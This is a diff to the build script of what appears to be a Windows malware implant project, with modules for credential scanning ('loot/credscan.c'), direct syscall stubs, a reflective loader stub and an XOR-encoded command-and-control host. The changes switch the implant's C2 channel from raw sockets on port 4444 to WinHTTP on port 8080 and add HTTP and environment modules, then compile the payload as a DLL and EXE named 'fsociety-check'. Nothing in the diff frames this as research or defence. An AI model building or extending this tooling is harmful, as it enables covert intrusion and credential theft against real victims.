@@ -49,6 +49,7 @@ PAYLOAD_SRC=(
     implant/src/modules/whiterose/wr_syscall.c
     implant/src/modules/whiterose/wr_syscall_stub.S
     implant/src/modules/loot/credscan.c
+    common/src/xor.c
 )
 PAYLOAD_INC=(
     -Iimplant/include
@@ -58,8 +59,9 @@ PAYLOAD_INC=(
     -Iimplant/src/modules/config
     -Iimplant/src/modules/injection
     -Iimplant/src/modules/whiterose
+    -Icommon/include
 )
-PAYLOAD_LIBS=(-lws2_32 -ladvapi32 -luser32 -lshell32 -lntdll)
+PAYLOAD_LIBS=(-lwinhttp -ladvapi32 -luser32 -lshell32 -lntdll)
 
 C_FILES=(
     "${PAYLOAD_SRC[@]}"
@@ -84,6 +86,10 @@ C_FILES=(
     implant/tests/test_wr_syscall_win.c
     common/include/xor.h
     common/src/xor.c
+    common/include/http.h
+    common/src/http.c
+    common/include/env.h
+    common/src/env.c
     common/tests/test_xor.c
     server/include/controller.h
     server/include/logger.h
@@ -159,7 +165,7 @@ if "$CC" -fanalyzer -x c -c /dev/null -o "$BUILD_DIR/analyzer-probe.o" \
     >/dev/null 2>&1; then
     for source in "${PAYLOAD_SRC[@]}"; do
         "$CC" -m64 -DBUILD_DLL \
-            -DFS_C2_HOST_ENC='"khmtjtjtk"' -DFS_C2_PORT=4444 \
+            -DFS_C2_HOST_ENC='"khmtjtjtk"' -DFS_C2_PORT=8080 \
             "${STRICT_CFLAGS[@]}" -fanalyzer -Wno-analyzer-fd-leak \
             "${PAYLOAD_INC[@]}" -c "$source" \
             -o "$BUILD_DIR/analyzer.o"
@@ -172,13 +178,13 @@ fi
 echo "[*] 5. payload build (DLL + EXE)"
 python3 scripts/gen_reflective_stub.py
 "$CC" -m64 -shared -DBUILD_DLL \
-    -DFS_C2_HOST_ENC='"khmtjtjtk"' -DFS_C2_PORT=4444 \
+    -DFS_C2_HOST_ENC='"khmtjtjtk"' -DFS_C2_PORT=8080 \
     "${STRICT_CFLAGS[@]}" \
     -o "$BUILD_DIR/fsociety-check.dll" \
     "${PAYLOAD_SRC[@]}" "${PAYLOAD_INC[@]}" "${PAYLOAD_LIBS[@]}"
 
 "$CC" -m64 -mwindows \
-    -DFS_C2_HOST_ENC='"khmtjtjtk"' -DFS_C2_PORT=4444 \
+    -DFS_C2_HOST_ENC='"khmtjtjtk"' -DFS_C2_PORT=8080 \
     "${STRICT_CFLAGS[@]}" \
     -o "$BUILD_DIR/fsociety-check.exe" \
     "${PAYLOAD_SRC[@]}" "${PAYLOAD_INC[@]}" "${PAYLOAD_LIBS[@]}"
